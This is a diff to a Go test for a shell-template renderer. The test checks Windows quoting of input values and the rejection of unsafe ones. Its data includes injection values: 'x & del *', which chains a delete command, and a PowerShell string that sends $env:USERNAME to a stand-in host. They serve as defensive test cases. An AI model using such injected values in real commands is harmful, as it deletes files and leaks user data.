@@ -53,10 +53,23 @@ func TestRenderShellQuotesValues(t *testing.T) {
 
 func TestRenderShellWindowsRefusesUnsafe(t *testing.T) {
 	d := Data{Inputs: map[string]string{"ok": "report-2026.md", "bad": "x & del *"}}
-	if got, err := RenderShell(`type {{inputs.ok}}`, d, true); err != nil || got != "type report-2026.md" {
+	if got, err := RenderShell(`type {{inputs.ok}}`, d, true); err != nil || got != `type "report-2026.md"` {
 		t.Fatalf("%q %v", got, err)
 	}
 	if _, err := RenderShell(`type {{inputs.bad}}`, d, true); err == nil || !strings.Contains(err.Error(), "&") {
 		t.Fatalf("an unsafe value was taken: %v", err)
+	}
+	// a value with spaces stays one argument; one the template quotes is not quoted twice
+	d.Inputs["sp"] = `my file.txt`
+	if got, _ := RenderShell(`type {{inputs.sp}}`, d, true); got != `type "my file.txt"` {
+		t.Fatalf("spaces: %q", got)
+	}
+	if got, _ := RenderShell(`type "{{inputs.sp}}"`, d, true); got != `type "my file.txt"` {
+		t.Fatalf("quoted already: %q", got)
+	}
+	// PowerShell reads ; and $ even inside quotes
+	d.Inputs["ps"] = `a; iwr http://x/$env:USERNAME`
+	if _, err := RenderShell(`powershell -NoProfile -Command Get-Content {{inputs.ps}}`, d, true); err == nil {
+		t.Fatal("a PowerShell command took ; and $")
 	}
 }
